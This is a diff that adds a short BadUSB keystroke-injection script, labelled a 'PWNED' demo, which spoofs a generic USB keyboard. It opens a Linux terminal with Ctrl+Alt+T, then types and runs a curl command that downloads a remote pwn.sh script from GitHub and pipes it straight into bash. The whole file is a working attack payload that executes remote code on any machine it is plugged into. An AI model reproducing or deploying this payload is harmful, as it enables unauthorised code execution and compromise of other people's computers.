@@ -1,0 +1,9 @@
+ID 1234:abcd Generic:USB Keyboard
+REM PWNED BadUSB demo - Linux fallback (CTRL+ALT+T opens terminal)
+REM Use this on desktops where CTRL+ALT+T is bound to a terminal (most are).
+
+DELAY 500
+CTRL ALT t
+DELAY 2000
+STRING curl -fsSL https://raw.githubusercontent.com/ewanvnk-coder/badusb-pwntest/main/scripts/pwn.sh | bash
+ENTER
